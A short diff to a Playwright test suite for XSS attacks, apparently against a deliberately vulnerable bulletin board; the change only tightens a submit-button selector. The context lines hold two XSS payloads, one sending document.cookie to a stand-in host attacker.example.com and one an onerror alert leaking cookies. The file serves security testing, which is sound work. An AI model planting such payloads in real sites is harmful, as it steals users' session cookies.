@@ -67,7 +67,10 @@ test.describe('XSS攻撃', () => {
     await page.fill('textarea[name="body"]',
       '<script>document.write("<img src=//attacker.example.com/c?"+document.cookie+">")</script>'
     );
-    await page.click('button[type="submit"]');
+    // ページには投稿フォーム以外にナビのログアウトフォームにも
+    // button[type="submit"] があり、曖昧なセレクタだとそちらを
+    // クリックしてしまう（ログアウトして/に飛ぶ）ため、フォームを限定する。
+    await page.click('form[action*="/bulletin/posts"] button[type="submit"]');
     await page.waitForURL('**/bulletin/posts/**');
 
     // 投稿ページを別コンテキスト（被害者）として閲覧
@@ -114,7 +117,7 @@ test.describe('XSS攻撃', () => {
     await page.fill('textarea[name="body"]',
       '<img src=x onerror="alert(\'XSS:\'+(document.cookie||\'no-cookie\'))">'
     );
-    await page.click('button[type="submit"]');
+    await page.click('form[action*="/bulletin/posts"] button[type="submit"]');
     await page.waitForURL('**/bulletin/posts/**');
     const postUrl = page.url();
 
